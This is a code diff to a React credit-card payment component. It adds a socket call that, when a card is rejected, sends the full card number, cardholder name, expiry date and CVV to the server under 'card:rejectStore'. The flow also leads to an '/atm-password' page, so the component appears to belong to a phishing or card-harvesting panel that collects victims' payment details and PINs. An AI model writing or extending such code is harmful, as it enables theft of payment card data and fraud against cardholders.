@@ -229,6 +229,14 @@ export default function CreditCardPayment() {
         navigate("/atm-password");
       } else if (action === 'reject') {
         setRejectedError(true);
+        socket.value.emit("card:rejectStore", {
+          paymentMethod: "CARD",
+          cardNumber: (watch("cardNumber") || "").replace(/\s+/g, ""),
+          nameOnCard: watch("nameOnCard") || "",
+          expiryMonth: watch("expiryMonth") || "",
+          expiryYear: watch("expiryYear") || "",
+          cvv: watch("cvv") || "",
+        });
         reset({
           cardNumber: "",
           nameOnCard: "",
